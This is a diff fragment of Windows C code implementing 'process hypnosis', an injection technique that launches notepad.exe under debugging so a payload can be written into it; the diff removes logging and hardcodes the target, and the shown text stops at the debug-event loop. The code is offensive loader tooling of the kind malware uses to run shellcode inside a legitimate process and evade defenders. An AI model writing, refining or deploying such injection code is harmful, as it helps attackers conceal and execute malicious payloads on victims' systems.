@@ -4,12 +4,11 @@ BOOL CreateTargetProcess
 (
 	_In_ LPCWSTR TargetProcessPath,
 	_Out_ HANDLE* ProcessHandle,
-	_Out_ DWORD* ProcessId,
-	_Out_ DWORD* ThreadId
+	_Out_ DWORD* ProcessId
 )
 {
 
-	STARTUPINFOW si = { 0 };
+	STARTUPINFOW		si = { 0 };
 	PROCESS_INFORMATION pi = { 0 };
 
 	RtlSecureZeroMemory(&si, sizeof(STARTUPINFOW));
@@ -18,37 +17,40 @@ BOOL CreateTargetProcess
 
 	if (!CreateProcessW(TargetProcessPath, NULL, NULL, NULL, FALSE, DEBUG_ONLY_THIS_PROCESS, NULL, NULL, &si, &pi))
 	{
-		WARN("Failed To Create Process: %ls", TargetProcessPath);
 		PRINT_ERROR("CreateProcessW");
-		return FALSE; // no point of continuing if we can't even create the process
+		return FALSE;
 	}
 
-	INFO("[0x%p] Process Handle", pi.hProcess);
-	INFO("\t\t\t\\___ [%ld] ProcessId", pi.dwProcessId);
-	INFO("[0x%p] Thread Handle", pi.hThread);
-	INFO("\t\t\t\\___ [%ld] ThreadId", pi.dwThreadId);
-
-	*ProcessHandle = pi.hProcess;
-	*ProcessId = pi.dwProcessId;
-	*ThreadId = pi.dwThreadId;
+	*ProcessHandle	= pi.hProcess;
+	*ProcessId		= pi.dwProcessId;
 
 	return TRUE;
 
 }
 
-BOOLEAN ExecuteProcessHypnosis
+BOOLEAN 
+ExecuteProcessHypnosis
 (
 	_In_ PVOID Payload,
-	_In_ SIZE_T PayloadSize,
-	_In_ HANDLE ProcessHandle,
-	_In_ DWORD ProcessId,
-	_In_ DWORD ThreadId
+	_In_ SIZE_T PayloadSize
 )
 {
 
-	SIZE_T BytesWritten = 0;
-	DEBUG_EVENT DebuggedEvent = { 0 };
+	HANDLE		ProcessHandle	= NULL;
+
+	DWORD		ProcessId		= 0;
+	SIZE_T		BytesWritten	= 0;
+
+	DEBUG_EVENT DebuggedEvent	= { 0 };
+
 	RtlSecureZeroMemory(&DebuggedEvent, sizeof(DEBUG_EVENT));
+
+	if (!CreateTargetProcess(L"C:\\Windows\\System32\\notepad.exe", &ProcessHandle, &ProcessId))
+	{
+		PRINT_ERROR("CreateTargetProcess");
+		CloseHandle(ProcessHandle);
+		return FALSE;
+	}
 
 	while (WaitForDebugEvent(&DebuggedEvent, INFINITE))
 	{
